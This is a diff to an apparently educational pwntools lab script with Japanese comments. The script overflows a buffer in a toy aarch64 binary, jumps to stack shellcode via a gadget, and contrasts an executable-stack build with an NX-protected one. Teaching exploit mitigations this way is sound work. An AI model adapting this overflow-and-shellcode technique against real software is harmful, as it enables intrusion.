@@ -1,6 +1,6 @@
 """NX 有効。ガジェット経由は通るが、スタック上のコードは NX が止める（対照つき）（Lv3）。"""
 
-from .common import *  # noqa: F401,F403
+from .common import *
 
 
 from .expect import run_simple
@@ -15,7 +15,7 @@ def run_level3_contrast() -> bool:
     アドレスは要らない。main の epilogue 直後の sp は buf+272 なので、272 バイト目から
     シェルコードを置けばそのまま飛べる。
     """
-    jmp_sp = ELF("./hello_aarch64", checksec=False).symbols["gadget_jmp_sp"]
+    jmp_sp = ELF(binary("hello_aarch64"), checksec=False).symbols["gadget_jmp_sp"]
 
     # scanf("%s") を通すため、シェルコードに空白文字（0x09-0x0d, 0x20）を含めない。
     # x0=0 は eor、1 は add、exit(93) は write の x8=64 に 29 を足して作る。
@@ -42,8 +42,8 @@ def run_level3_contrast() -> bool:
     log.info(f"gadget_jmp_sp = {jmp_sp:#x}  shellcode = {len(sc)} バイト")
 
     results = {}
-    for name, binary in (("execstack", "./hello_aarch64"), ("nx", "./hello_aarch64_nx")):
-        io = process(binary)
+    for name, bin_name in (("execstack", "hello_aarch64"), ("nx", "hello_aarch64_nx")):
+        io = process(binary(bin_name))
         io.sendline(payload)
         io.shutdown("send")
         out = io.recvall(timeout=4)
